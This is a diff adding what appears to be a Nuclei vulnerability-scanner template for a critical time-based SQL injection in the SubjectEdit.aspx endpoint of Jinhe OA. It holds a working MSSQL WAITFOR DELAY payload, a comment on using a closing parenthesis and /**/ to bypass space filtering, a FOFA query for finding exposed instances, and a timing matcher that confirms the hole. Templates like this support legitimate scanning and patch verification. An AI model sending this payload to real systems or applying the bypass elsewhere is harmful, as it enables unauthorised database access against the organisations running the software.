@@ -1,0 +1,37 @@
+id: jinhe-oa-subjectedit-sql-injection
+
+info:
+  name: 金和OA SubjectEdit.aspx SQL注入漏洞
+  author: Tjpan
+  severity: critical
+  classification:
+    cwe-id:
+      - 89
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 8.8
+  tags: jinher, oa, sql-injection, time-based
+  metadata:
+    fofa-query: app="金和网络-金和OA"
+    product: 金和OA
+    vendor: 金和网络
+    version: "C6 及更多未明确版本"
+
+http:
+  - raw:
+      - |-
+        @timeout: 30s
+        GET /c6/Jhsoft.Web.accept/SubjectEdit.aspx/?id=1)WAITFOR/**/DELAY+'0:0:5'-- HTTP/1.1
+        Host: {{Hostname}}
+        Accept-Language: zh-CN,zh;q=0.9
+        Upgrade-Insecure-Requests: 1
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:134.0) Gecko/20100101 Firefox/134.0
+        Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+        Accept-Encoding: gzip, deflate, br
+        Cookie: ASP.NET_SessionId=woqhdwkih2whsz02t3cmubzu
+        Connection: keep-alive
+
+    # id 参数 MSSQL 时间盲注：) 闭合 + /**/ 代替空格绕过过滤
+    matchers:
+      - type: dsl
+        dsl:
+          - status_code == 200 && duration>=5 && duration<=12
